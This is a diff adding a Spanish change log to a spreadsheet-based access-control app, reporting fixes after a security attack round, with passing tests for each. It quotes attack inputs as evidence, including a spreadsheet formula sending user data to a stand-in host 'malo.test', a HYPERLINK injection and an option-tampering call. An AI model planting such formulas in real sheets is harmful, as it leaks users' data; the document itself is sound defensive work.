@@ -102,3 +102,38 @@ acd772e T-085: ticket
      - *Después:* añade las 3 nuevas funciones `ENTRADA` de T-087 (`apiEntrarConClave`, `apiEstrenarClave`, `apiEntrarConDispositivo`) manteniendo intactas las 4 reglas de superficie segura.
 2. **Etiqueta del botón de cambio de contraseña en móvil (`src/Index.html`):** se usó `Mi contraseña` (con `title="Cambiar mi contraseña"`) en lugar de `Cambiar contraseña` para que siga disponible para `CONSULTA` sin colisionar con la comprobación de `test/t024_interfaz.test.js` (caso 11), que exige `data-solo-escritura="1"` en todo botón cuyo texto empiece por «Cambiar» (operación de reproceso).
 3. **`adminInstalarStockLight` (`src/Instalacion.js`):** crea el primer `ADMIN` con `crearUsuarioConClave` y devuelve `usuario`, `clave_temporal` y `url`, manteniendo `enlace` con `?k=` para compatibilidad con `test/t011_puesta_en_marcha.test.js` (el enlace antiguo no concede acceso porque el usuario ya tiene `clave_hash`).
+
+---
+
+## Ronda 1 (corrección tras ataque independiente sobre `94b58ae`)
+
+### Demostración de fallos en `94b58ae` frente a resultados tras la corrección
+
+| Punto | Resultado en `94b58ae` (antes) | Resultado tras la corrección (ahora) | Prueba en `test/t087_usuario_contrasena.test.js` |
+| :--- | :--- | :--- | :--- |
+| **1. Fórmulas en la hoja** | 5 fallos con `=importdata("https://malo.test/?"&usuarios!n2)` escribían la fórmula en `LOG_OPERACIONES` (`true`); `=HYPERLINK("http://malo")` quedaba en `DISPOSITIVOS.descripcion` (`true`); `crearUsuarioConClave('=AdminMalo', ...)` aceptaba el nombre (`=AdminMalo`). | 0 filas en `LOG_OPERACIONES` y 0 fórmulas en ninguna hoja; usuario inválido tratado como inexistente con cálculo de hash sin recortar entrada; `descripcion` saneada a `HYPERLINK(http//malo)` (respaldo `Navegador`, máx. 100); `crearUsuario` y `crearUsuarioConClave` rechazan nombres que empiecen por `= + - @`. | Caso 16 (`PASS`) |
+| **2. Llenar la hoja y clave > 64** | 200 intentos con 40 usuarios inventados creaban **40 filas** en `LOG_OPERACIONES` y subían `DATOS_VERSION` de `6 -> 46`; contraseñas > 64 caracteres se pasaban enteras al cálculo HMAC/PBKDF2. | **0 filas** en `LOG_OPERACIONES` y `DATOS_VERSION` intacta; usuario real sigue dejando exactamente 1 fila por bloqueo; contraseñas > 64 caracteres devuelven `CREDENCIALES_INVALIDAS` haciendo el hash simulado sobre texto fijo corto (`'clave-invalida-longitud'`). | Caso 17 (`PASS`) |
+| **3. `apiSalir` con sesión falsa** | 20 llamadas con sesiones inventadas subían `SESIONES_VERSION` de `5 -> 25`. | `SESIONES_VERSION` **no cambia** con sesiones falsas y devuelve `{ success: true }` igual que con una válida; solo sube si la sesión existía en caché (y solo bloquea/escribe `DISPOSITIVOS` si el token de dispositivo existía activo). | Caso 18 (`PASS`) |
+| **4. Intentos a la vez** | Un fallo de `entrarConClave` hacía `0` llamadas a `lock.waitLock`: lecturas y escrituras del contador sin bloqueo. | `entrarConClave`, `estrenarClave` y `cambiarMiClave` divididos en fase 1 (hash fuera del bloqueo) y fase 2 (dentro de un único `_conBloqueo_`: relee contador y `USUARIOS` fresco, comprueba `BLOQUEADO` incluso con clave buena, comprueba que `clave_hash` y `version_credenciales` no cambiaron, decide y escribe). Con 30 peticiones simultáneas (29 malas + 1 buena), máx. 5 fallos y la buena queda bloqueada; fallo de lock devuelve `ERROR_SERVIDOR` sin revelar validez; mismo camino para inexistentes. | Caso 19 (`PASS`) |
+| **5. Opciones del navegador por dentro** | 6.º fallo de `apiLlamar(ses, 'apiCambiarMiClave', [..., { intentosMaximos: 1e6 }])` devolvía `CREDENCIALES_INVALIDAS` (sin bloquear). | Todas las funciones `api*` de `src/Código.js` que llaman a `crearServicioAcceso_` (`apiListarUsuarios`, `apiCrearUsuario`, `apiRegenerarEnlace`, `apiDesactivarUsuario`, `apiCrearUsuarioConClave`, `apiRestablecerClave`, `apiCerrarSesionesUsuario`, `apiCambiarMiClave`, además de las 7 de entrada) filtran sus opciones con `_opcionesEntrada_(options)`. Bloquea al 5.º fallo. | Caso 20 (`PASS`) |
+
+### Cambios aplicados en Ronda 1
+- `src/Seguridad.js`:
+  - Validación de nombres sin prefijo `= + - @` en `crearUsuario` y `crearUsuarioConClave`.
+  - Nuevo helper `_sanearDescripcionDispositivo_(raw)` para `DISPOSITIVOS.descripcion` (solo letras/números Unicode, espacios y `. , - _ ( ) /`; elimina del inicio todo lo que no sea letra o número; máximo 100; respaldo `'Navegador'`).
+  - `_conBloqueo_` trata `waitLock(...) === false` igual que una excepción de bloqueo (provocando `ERROR_SERVIDOR` en la capa API).
+  - `entrarConClave`, `estrenarClave` y `cambiarMiClave` refactorizados en dos fases (`_fase1..._` fuera de bloqueo + `_fase2..._` dentro de un único `_conBloqueo_`), con `_leerUsuariosFresco_()`, comprobación de `esUsuarioValido_` sin recortar, texto fijo corto en hash simulado para contraseñas > 64 caracteres, verificación de que `clave_hash` y `version_credenciales` no hayan cambiado entre fases, y bloqueo sin escribir `LOG_OPERACIONES` ni `DATOS_VERSION` para usuarios inexistentes.
+  - `salir(sesion, tokenDispositivo)` comprueba primero `cache.get(claveSesion)` antes de borrar y subir `SESIONES_VERSION`, y comprueba existencia activa antes de adquirir bloqueo para revocar `DISPOSITIVOS`.
+- `src/Código.js`: `_opcionesEntrada_(options)` aplicado en las 8 funciones `api*` de gestión de usuarios y cambio de contraseña que invocan `crearServicioAcceso_`.
+- `test/t087_usuario_contrasena.test.js`: añadidos casos 16 a 20 (20/20 en verde).
+- Sin cambios en motor, `importacion/` ni `Repository.js`.
+
+### Pruebas Ronda 1
+- `node test/run_all.js`: **87/87 suites, 831 pruebas superadas, 0 fallos** (`logs/T-087/tests.txt`).
+- `node test/run_all_fechas.js` (`+1d`, `+7d`, `+30d`): **87/87 suites en cada fecha, 0 fallos** (`logs/T-087/tests_fechas.txt`).
+
+### Dudas (Ronda 1)
+1. **Validación de `nombre` en `crearUsuario` además de `crearUsuarioConClave` (`src/Seguridad.js`):** se aplicó el rechazo de nombres que empiecen por `= + - @` también en el método legado `crearUsuario` para que ninguna alta de usuario pueda introducir fórmulas en `USUARIOS` ni en `LOG_OPERACIONES`.
+2. **Comprobación previa en `salir` para `tokenDispositivo` (`src/Seguridad.js`):** además de evitar subir `SESIONES_VERSION` con sesiones falsas, se evita adquirir bloqueo si el `tokenDispositivo` recibido no corresponde a ningún dispositivo activo en `DISPOSITIVOS`.
+3. **Métodos internos de 2 fases en `ServicioAcceso` (`_fase1EntrarConClave_`, `_fase2EntrarConClave_`, `_fase1EstrenarClave_`, `_fase2EstrenarClave_`, `_fase1CambiarMiClave_`, `_fase2CambiarMiClave_`, `_leerUsuariosFresco_`):** terminan en `_` (privados de instancia, no expuestos en Apps Script) y permiten reproducir de forma determinista las 30 peticiones concurrentes en la prueba 19.
+
